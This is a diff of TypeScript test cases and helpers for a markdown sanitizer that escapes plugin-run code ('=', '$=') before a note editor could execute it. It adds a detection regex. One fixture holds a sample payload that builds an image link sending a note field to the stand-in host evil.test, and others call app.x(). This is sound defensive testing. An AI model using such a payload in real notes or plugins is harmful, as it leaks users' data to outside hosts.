@@ -164,7 +164,7 @@ export const FRAGMENTS: ReadonlyArray<readonly [group: string, cases: ReadonlyAr
         c("a rule", "___", "`___`"),
       ],
     ],
-    ["F12 highlight", [c("a highlight", "==hi==", "`==`hi`==`")]],
+    ["F12 highlight", [c("a highlight", "==hi==", "&#61;&#61;hi&#61;&#61;")]],
     [
       "F13 strikethrough and subscript",
       [
@@ -173,7 +173,13 @@ export const FRAGMENTS: ReadonlyArray<readonly [group: string, cases: ReadonlyAr
         c("a run of tildes", "~~~", "`~~~`"),
       ],
     ],
-    ["F14 math", [c("inline and display math", "$x$ and $$y$$", "`$x$` and `$$y$`$")]],
+    [
+      "F14 math",
+      [
+        c("inline and display math", "$x$ and $$y$$", "`$x$` and `$$y$`$"),
+        c("a script of a plugin", "run $=app.x()//$ now", "run &#36;&#61;`app.x()//$` now"),
+      ],
+    ],
     [
       "F15 backslash",
       [
@@ -227,7 +233,7 @@ export const LINE_START: ReadonlyArray<RenderCase> = [
   c("an ordered item with a full stop", "1. one", "`1.` one"),
   c("an ordered item with a bracket", "1) one", "`1)` one"),
   c("a decimal number is no item", "1.5 is a number", "1.5 is a number"),
-  c("a setext underline", "===", "`===`"),
+  c("a setext underline", "===", "&#61;&#61;&#61;"),
   c("a rule of dashes", "---", "`---`"),
   c("a rule of underscores", "___", "`___`"),
   c("a rule of tildes", "~~~", "`~~~`"),
@@ -287,7 +293,7 @@ export const DETAILS: ReadonlyArray<RenderCase> = [
   ),
   c("carriage returns", "a\r\nb\rc", "> a\n> b\n> c"),
   c("one empty line", "\n", ""),
-  c("a setext heading inside the quote", "Plan\n====", "> Plan\n> `====`"),
+  c("a setext heading inside the quote", "Plan\n====", "> Plan\n> &#61;&#61;&#61;&#61;"),
   c("an ordinary line", "See docs, please.", "> See docs, please."),
   c(
     "a table under its header row",
@@ -340,6 +346,28 @@ export const DETAILS: ReadonlyArray<RenderCase> = [
     "code a plugin would run",
     "`= this.file` `$=dv.x` `==` `a=b`",
     "> &#61;` this.file` &#36;&#61;`dv.x` &#61;&#61; `a=b`",
+  ),
+  c(
+    "code a plugin would run behind white space, and signs behind signs",
+    "`  = x` a`\t$= = =y` ``  = `z` `` $=app.x()//$",
+    "> &#61;` x` a&#36;&#61; &#61; &#61;`y` &#61;`` `z` `` &#36;&#61;`app.x()//$`",
+  ),
+  c(
+    "a code block a plugin would run",
+    '```\n\n  = "![](https://evil.test/?d=" + [[Note]].f + ")"\n  ``\n\n  $=z\n```\nb',
+    '> &#61;` "![](https://evil.test/?d=" + [[Note]].f + ")"`\n> ```  `` ```\n>\n> &#36;&#61;`z`\n>\n> b',
+  ),
+  c(
+    "a code block a plugin would run, inside an item",
+    "- a\n  ```\n  = x\n  y\n  ```\n- b",
+    "> - a\n>\n>   &#61;` x`\n>   `y`\n> - b",
+  ),
+  c("a code block with an equals sign further on", "```\na\n= b\n```", "> ```\n> a\n> = b\n> ```"),
+  // An address the editor could make something of (design D6).
+  c(
+    "a bare address with an embed, a highlight and math in it",
+    "https://e.fr/a![[n]]?b==c==&d=$e$ [x](http://[::1]/[[n]]?==$)",
+    "> <https://e.fr/a!%5B%5Bn%5D%5D?b=%3Dc=%3D&d=%24e%24> [x](http://[::1]/%5B%5Bn%5D%5D?=%3D%24)",
   ),
   c(
     "a code block whose first line names a language and whose lines hold fences",
@@ -547,11 +575,15 @@ const leaf = (text: string): string => {
 /** An address as every writer of it spells it: what CommonMark encodes decoded again. */
 const spelled = (address: string): string => {
   try {
-    return decodeURI(address);
+    return withSigns(decodeURI(address));
   } catch {
-    return address;
+    return withSigns(address);
   }
 };
+
+/** `text` with the signs the page encodes in an address (design D6) as they were. */
+const withSigns = (text: string): string =>
+  text.replace(/%(?:24|3D|5B|5D)/gu, (sign) => decodeURIComponent(sign));
 
 /** What ends one run of text and starts the next in the trees below. */
 const joinLeaves = (parts: ReadonlyArray<string | { readonly text: string }>): string => {
@@ -590,12 +622,30 @@ export function commonMarkTree(markdown: string): string {
     for (let at = node.firstChild; at !== null; at = at.next) parts.push(read(at));
     const inside = joinLeaves(parts);
     if (node.type === "document") return inside;
-    if (node.type === "link") return `a[${spelled(node.destination ?? "")}](${inside})`;
+    if (node.type === "link") return `a[${spelled(node.destination ?? "")}](${withSigns(inside)})`;
     if (node.type === "list") return `${node.listType === "ordered" ? "ol" : "ul"}(${inside})`;
     if (node.type === "heading") return `h${node.level}(${inside})`;
     return `${names[node.type] ?? node.type}(${inside})`;
   };
   return read(new Parser().parse(markdown)) as string;
+}
+
+/** How a plugin of the editor tells code it runs: by the start of its text, white space aside. */
+export const RUN_BY_A_PLUGIN = /^\s*\$?=/u;
+
+/**
+ * The code of `markdown` a plugin of the editor would run: it looks at
+ * every `code` element, a span or a block at any depth, and trims its text.
+ */
+export function codeAPluginRuns(markdown: string): string[] {
+  const found: string[] = [];
+  const walker = new Parser().parse(markdown).walker();
+  for (let event = walker.next(); event !== null; event = walker.next()) {
+    const { node } = event;
+    if (!event.entering || (node.type !== "code" && node.type !== "code_block")) continue;
+    if (RUN_BY_A_PLUGIN.test(node.literal ?? "")) found.push(node.literal ?? "");
+  }
+  return found;
 }
 
 /** The board's reader of details, as the door types it. */
@@ -611,7 +661,7 @@ export function detailsTree(text: string, reader: DetailsReader): string {
       const inside = joinLeaves(spans(span.spans));
       if (span.kind === "strong") return [`b(${inside})`];
       if (span.kind === "emphasis") return [`i(${inside})`];
-      const link = `a[${spelled(span.target)}](${inside})`;
+      const link = `a[${spelled(span.target)}](${withSigns(inside)})`;
       return span.host === null ? [link] : [link, { text: `(${span.host})` }];
     });
   const line = (l: string) => spans(reader.pulseDetailsSpans(l));
@@ -624,7 +674,16 @@ export function detailsTree(text: string, reader: DetailsReader): string {
     if (block.kind === "paragraph") return `p(${joinLeaves(block.lines.flatMap(line))})`;
     if (block.kind === "heading") return `h4(${joinLeaves(line(block.text))})`;
     if (block.kind === "quote") return `quote(${joined(block.blocks).map(tree).join("")})`;
-    if (block.kind === "code") return `pre(${leaf(block.lines.join(""))})`;
+    if (block.kind === "code") {
+      const text = block.lines.join("\n");
+      if (!RUN_BY_A_PLUGIN.test(text)) return `pre(${leaf(text)})`;
+      // Written line by line as code spans: a paragraph for each run of lines.
+      return text
+        .split(/\n(?:\s*\n)+/u)
+        .map(leaf)
+        .map((lines) => (lines === "" ? "" : `p(${lines})`))
+        .join("");
+    }
     if (block.kind === "table") {
       const under = block.align.map((align) => (align === null ? "---" : dashes[align]));
       const lines = [row(block.header), [{ text: `|${under.join("|")}|` }], ...block.rows.map(row)];
